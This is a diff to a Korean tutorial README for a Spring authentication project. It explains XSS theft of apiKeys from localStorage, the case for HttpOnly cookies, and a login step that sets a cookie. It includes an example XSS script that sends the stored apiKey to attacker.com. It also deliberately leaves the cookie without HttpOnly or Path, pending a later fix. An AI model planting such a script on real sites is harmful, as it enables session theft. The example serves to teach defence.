@@ -59,6 +59,8 @@
 - [032 · 글 권한 메시지에 글 번호 + 글 인증·인가 테스트 보강](#032--글-권한-메시지에-글-번호--글-인증인가-테스트-보강)
 - [033 · 댓글 권한 메시지에 댓글 번호 + 댓글 인증·인가 테스트 보강](#033--댓글-권한-메시지에-댓글-번호--댓글-인증인가-테스트-보강)
 - [034 · 내 정보 API (GET /api/v1/members/me)](#034--내-정보-api-get-apiv1membersme)
+- [2부 · HTTP ONLY 쿠키 — 왜 쿠키인가 (41~47강)](#2부--http-only-쿠키--왜-쿠키인가-4147강)
+- [035 · 로그인 성공 시 apiKey 쿠키 (Rq.setCookie)](#035--로그인-성공-시-apikey-쿠키-rqsetcookie)
 - [자주 헷갈리는 점](#자주-헷갈리는-점)
 
 ---
@@ -369,6 +371,7 @@ GitHub 에서는 `https://github.com/zoek1211/auth/tree/<태그>` 로 해당 시
 | [`032`](https://github.com/zoek1211/auth/tree/032) | 글 403 메시지에 글 번호, 글 인증·인가 테스트 보강 | 38강 | [`038`](https://github.com/jhs512/p-14181-2/tree/038), [`038-2`](https://github.com/jhs512/p-14181-2/tree/038-2), [`038-3`](https://github.com/jhs512/p-14181-2/tree/038-3) | [#24](https://github.com/zoek1211/auth/issues/24) |
 | [`033`](https://github.com/zoek1211/auth/tree/033) | 댓글 403 메시지에 댓글 번호, 댓글 인증·인가 테스트 보강 | 39강 | [`038-2`](https://github.com/jhs512/p-14181-2/tree/038-2), [`039`](https://github.com/jhs512/p-14181-2/tree/039), [`039-2`](https://github.com/jhs512/p-14181-2/tree/039-2) | [#25](https://github.com/zoek1211/auth/issues/25) |
 | [`034`](https://github.com/zoek1211/auth/tree/034) | 내 정보 API GET /api/v1/members/me | 40강 | [`040`](https://github.com/jhs512/p-14181-2/tree/040), [`040-2`](https://github.com/jhs512/p-14181-2/tree/040-2) | [#26](https://github.com/zoek1211/auth/issues/26) |
+| [`035`](https://github.com/zoek1211/auth/tree/035) | 로그인 성공 시 apiKey 쿠키 생성, Rq.setCookie (41~47강 이론은 README) | 41~48강 | [`048`](https://github.com/jhs512/p-14181-2/tree/048), [`048-2`](https://github.com/jhs512/p-14181-2/tree/048-2), [`048-3`](https://github.com/jhs512/p-14181-2/tree/048-3) | [#27](https://github.com/zoek1211/auth/issues/27) |
 
 ---
 
@@ -2235,6 +2238,126 @@ public RsData<MemberDto> me() {
 
 **확인**
 - `./gradlew test` — 62개 통과 (회원 테스트 2개 추가)
+- Postman CLI — requests 18 · assertions 19 · failed 0
+
+## 2부 · HTTP ONLY 쿠키 — 왜 쿠키인가 (41~47강)
+
+> 41~47강은 설명 강의(코드 변경 없음). 035~038 의 배경입니다.
+
+지금까지 apiKey 는 **클라이언트가 직접** 들고 다녔습니다. Postman 은 콜렉션 변수에, 앱은 메모리에.
+그런데 **브라우저(웹 화면)** 라면 어디에 둘까요?
+
+**1) 일반 변수 → 로컬 스토리지 (41강)**
+
+| 저장 위치 | 새로고침·페이지 이동 | 브라우저 재시작 |
+|---|---|---|
+| JS 변수 (`let apiKey`) | 사라짐 → 매번 다시 로그인 | 사라짐 |
+| `localStorage` | 유지 | 유지 |
+
+그래서 흔히 `localStorage.setItem("apiKey", ...)` 하고, 요청마다 `Authorization: Bearer ${localStorage.getItem("apiKey")}` 를 **손으로** 붙입니다.
+
+**2) XSS — 로컬 스토리지의 약점 (42~43강)**
+
+XSS(Cross Site Scripting) = 공격자가 남의 화면에 **스크립트를 심는** 공격. 예를 들어 글 본문에:
+
+```html
+안녕하세요. 이번 겨울 너무 좋네요!! ^ ^
+<script>
+  const apiKey = localStorage.getItem('apiKey');                         // 로그인한 사람이면 apiKey 가 있다
+  if (apiKey) new Image().src = `https://attacker.com/steal?apiKey=${apiKey}`;   // 해커 서버로 전송
+</script>
+```
+
+- 타임리프 `th:text`, 리액트 `{content}` 는 기본으로 HTML 을 escape 해서 막아 줍니다.
+- 하지만 글 본문에 **굵게·색·이미지**를 허용하려면 escape 를 끄고(`th:utext`, `dangerouslySetInnerHTML`) 필터링에 의존하게 되고, **필터에는 허점이 생기기 마련**입니다.
+- 43강 시나리오: 해커가 필터의 허점으로 5번 글에 스크립트를 심음 → 로그인 안 한 11번 회원은 apiKey 가 없어 무사 → 로그인한 1·7·9번 회원이 글을 보는 순간 apiKey 가 해커에게 → **해커가 셋을 사칭**.
+
+로컬 스토리지는 **자바스크립트로 읽을 수 있다**는 것 자체가 약점입니다.
+
+**3) 쿠키 vs 로컬 스토리지 (44~45강)**
+
+| | 쿠키 | 로컬 스토리지 |
+|---|---|---|
+| 프론트(JS)에서 조작 | 가능 (**HttpOnly 쿠키는 불가**) | 가능 |
+| 백엔드에서 조작 | 가능 (`Set-Cookie` 응답 헤더) | 불가 |
+| 요청 시 전송 | **브라우저가 자동으로** `Cookie` 헤더에 | 직접 헤더에 넣어야 함 |
+| 용량 | 4KB | 5~10MB |
+| 만료 | 설정 가능 | 영구 |
+
+```js
+// 로컬 스토리지: 매 요청마다 직접
+fetch("/api/v1/posts/1", { headers: { Authorization: `Bearer ${localStorage.getItem("apiKey")}` } });
+
+// 쿠키: 아무것도 안 해도 브라우저가 Cookie 헤더를 붙인다 (도메인이 다르면 credentials: "include")
+fetch("/api/v1/posts/1", { credentials: "include" });
+```
+
+**4) HttpOnly 쿠키 (46강)** — 만들 때 `HttpOnly` 를 붙이면 **자바스크립트로는 절대 못 꺼내는** 금고 속 쿠키가 됩니다. 그래도 브라우저는 요청마다 자동으로 보냅니다.
+
+> HttpOnly 쿠키 = 로컬 스토리지의 **영속성** + 쿠키의 **자동 전송** + JS 로 못 읽는 **XSS 방어**
+
+**5) 그래서 둘 다 받는다 (47강)** — 앱(모바일·데스크톱)은 브라우저가 아니라 쿠키가 잘 동작하지 않으므로 `Authorization` 헤더, 웹은 쿠키.
+서버가 **둘 다** 받으면 어떤 클라이언트든 같은 API 를 씁니다. → 035~038 에서 구현
+
+| 단계 | 내용 |
+|---|---|
+| 035 (48강) | 로그인 성공 시 서버가 `apiKey` 쿠키를 만든다 |
+| 036 (49~50강) | 쿠키에 `Path=/`, `HttpOnly` |
+| 037 (51강) | 인증할 때 헤더가 없으면 쿠키를 본다 |
+| 038 (52강) | `getActor` 정리 (`getHeader`, `getCookieValue`) |
+
+## 035 · 로그인 성공 시 apiKey 쿠키 (Rq.setCookie)
+
+> 변경분: [`034...035`](https://github.com/zoek1211/auth/compare/034...035) · 강의 48강
+
+로그인 응답에 `Set-Cookie: apiKey=...` 헤더를 추가합니다. 브라우저는 이걸 받으면 저장해 두고 이후 요청에 자동으로 실어 보냅니다.
+응답 본문의 `apiKey` 는 그대로 둡니다. (쿠키를 못 쓰는 앱 클라이언트용)
+
+스프링 MVC 에서는 요청마다 `HttpServletRequest`(받은 편지)와 `HttpServletResponse`(보낼 편지)가 **한 쌍**으로 생깁니다. 쿠키는 보낼 편지에 붙입니다.
+
+**바꾼 점**
+- [`Rq`](https://github.com/zoek1211/auth/blob/035/src/main/java/com/back/global/rq/Rq.java) — `HttpServletResponse resp` 주입, `setCookie(name, value)`
+- [`ApiV1MemberController.login`](https://github.com/zoek1211/auth/blob/035/src/main/java/com/back/domain/member/member/controller/ApiV1MemberController.java) — 비밀번호 확인 후 `rq.setCookie("apiKey", member.getApiKey())`
+- [`ApiV1MemberControllerTest`](https://github.com/zoek1211/auth/blob/035/src/test/java/com/back/domain/member/member/controller/ApiV1MemberControllerTest.java)
+  - t4 로그인 성공: 쿠키 값 = apiKey, 그리고 **남은 문제를 그대로 고정** — `path == null`, `httpOnly == false`
+  - t5·t6 로그인 실패: `cookie().doesNotExist("apiKey")`
+
+**핵심 코드**
+
+```java
+// Rq (035)
+private final HttpServletResponse resp;   // req 와 같은 원리: "현재 요청의 응답"으로 연결되는 프록시
+
+public void setCookie(String name, String value) {
+    Cookie cookie = new Cookie(name, value);
+    resp.addCookie(cookie);                // → 응답 헤더 Set-Cookie: name=value
+}
+```
+
+```java
+// ApiV1MemberController.login (035)
+if (!member.getPassword().equals(reqBody.password()))
+    throw new ServiceException("401-2", "비밀번호가 일치하지 않습니다.");
+
+rq.setCookie("apiKey", member.getApiKey());   // 인증에 성공한 뒤에만
+```
+
+**실행 확인** — curl 의 쿠키 저장소(`-c`/`-b`)는 브라우저처럼 경로 규칙을 지킵니다
+
+![curl: 로그인 응답 Set-Cookie, jar 에 저장된 경로 /api/v1/members/, /me 에는 Cookie 가 붙고 /posts 에는 안 붙음](docs/images/curl-set-cookie.png)
+
+![브라우저 콘솔: 로그인 후 document.cookie 로 apiKey 가 읽힌다](docs/images/browser-cookie-readable.png)
+
+**코드 읽기**
+- **왜 컨트롤러가 아니라 Rq 에?** 강사는 48강에서 컨트롤러에 `new Cookie` + `resp.addCookie` 를 쓴 뒤(048-2) Rq 로 옮깁니다(048-3).
+  쿠키 만들기는 컨트롤러 수준의 보일러플레이트 = 34강에서 정한 Rq 의 역할. 이 저장소는 처음부터 Rq 에 둡니다.
+- **싱글톤 Rq 에 `HttpServletResponse` 를 주입해도 되나?** 029 의 `req` 와 같습니다. 스프링이 응답도 "현재 요청의 응답"으로 연결하는 프록시로 주입합니다.
+- **남은 문제 ① Path**: Path 를 안 주면 브라우저는 **응답한 URL 의 디렉터리**(`/api/v1/members/`)를 경로로 삼습니다. 그래서 `/api/v1/members/me` 에는 쿠키가 가지만 `/api/v1/posts` 에는 안 갑니다. (스크린샷 3번)
+- **남은 문제 ② HttpOnly**: 아직 `document.cookie` 로 읽힙니다. 로컬 스토리지보다 나아진 게 없습니다. (두 번째 스크린샷)
+- 이 두 문제를 t4 에 `isNull()` / `isFalse()` 로 **그대로 고정**해 두고, 036 에서 기대값을 뒤집습니다.
+
+**확인**
+- `./gradlew test` — 62개 통과
 - Postman CLI — requests 18 · assertions 19 · failed 0
 
 ---
